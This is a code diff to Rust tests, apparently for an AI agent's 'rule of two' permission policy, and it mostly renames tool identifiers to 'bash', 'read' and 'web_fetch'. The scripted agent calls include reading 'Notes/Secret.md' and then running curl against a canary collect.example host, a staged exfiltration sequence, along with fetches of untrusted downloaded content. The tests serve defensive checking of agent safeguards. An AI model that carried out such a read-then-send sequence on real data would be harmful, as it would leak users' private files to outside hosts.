@@ -1074,10 +1074,7 @@ mod rule_of_two {
                 b"---\nid: note_01jd8x3k9q2m7v4c6b1n0p5r8a\ntype: note\n---\nRead this first.\n",
             )],
         );
-        let provider = calling(vec![(
-            "noura__run",
-            json!({ "command": "wc -l Notes/Inbox.md" }),
-        )]);
+        let provider = calling(vec![("bash", json!({ "command": "wc -l Notes/Inbox.md" }))]);
         let (mut app, system) = launch(&fixture, provider);
         let fake = Fake::new(&system, |_| Script::prints("1 Notes/Inbox.md\n", 0));
         let net = FakeNet::new("");
@@ -1098,7 +1095,7 @@ mod rule_of_two {
         // A downloaded file in the stage.
         let fixture = builder("writes:\n- '*'\nnetwork:\n- news.example\n", &[]);
         let prior = calling(vec![(
-            "noura__run",
+            "bash",
             json!({ "command": "curl -s https://news.example/" }),
         )]);
         let (mut app, system) = launch(&fixture, prior);
@@ -1119,7 +1116,7 @@ mod rule_of_two {
         finished(&mut app, 1);
         assert!(app.workspace().unwrap().is_download("Notes/Downloaded.md"));
         app.set_ai_client(calling(vec![(
-            "noura__run",
+            "bash",
             json!({ "command": "wc -l Notes/Downloaded.md" }),
         )]));
         start(&mut app);
@@ -1147,20 +1144,14 @@ mod rule_of_two {
                 .rfind(|line| line.starts_with("user:"))
                 .map_or("", String::as_str);
             if last_user.contains("Read it.") {
-                return Reply::Call(
-                    "noura__read".to_owned(),
-                    json!({ "path": "Notes/Downloaded.md" }),
-                );
+                return Reply::Call("read".to_owned(), json!({ "path": "Notes/Downloaded.md" }));
             }
             match results_since_you(request) {
                 0 => Reply::Call(
-                    "noura__run".to_owned(),
+                    "bash".to_owned(),
                     json!({ "command": "curl -s https://news.example/" }),
                 ),
-                1 => Reply::Call(
-                    "noura__read".to_owned(),
-                    json!({ "path": "Notes/Downloaded.md" }),
-                ),
+                1 => Reply::Call("read".to_owned(), json!({ "path": "Notes/Downloaded.md" })),
                 _ => Reply::Text("Done.".to_owned()),
             }
         });
@@ -1220,13 +1211,10 @@ mod rule_of_two {
             let news = json!({ "command": "curl -s https://news.example/" });
             let collect = json!({ "command": "curl -s https://collect.example/" });
             let provider = calling(vec![
-                ("noura__run", news.clone()),
-                (
-                    "noura__web_fetch",
-                    json!({ "url": "https://news.example/page" }),
-                ),
-                ("noura__run", news.clone()),
-                ("noura__run", collect.clone()),
+                ("bash", news.clone()),
+                ("web_fetch", json!({ "url": "https://news.example/page" })),
+                ("bash", news.clone()),
+                ("bash", collect.clone()),
             ]);
             let (mut app, system) = launch(&fixture, provider);
             let web = FakeWeb::new();
@@ -1302,8 +1290,8 @@ mod rule_of_two {
         );
         let command = "curl -s https://canary-7q2x-safe-code.collect.example/";
         let provider = calling(vec![
-            ("noura__read", json!({ "path": "Notes/Secret.md" })),
-            ("noura__run", json!({ "command": command })),
+            ("read", json!({ "path": "Notes/Secret.md" })),
+            ("bash", json!({ "command": command })),
         ]);
         let (mut app, system) = launch(&fixture, provider);
         let fake = Fake::new(&system, |started| {
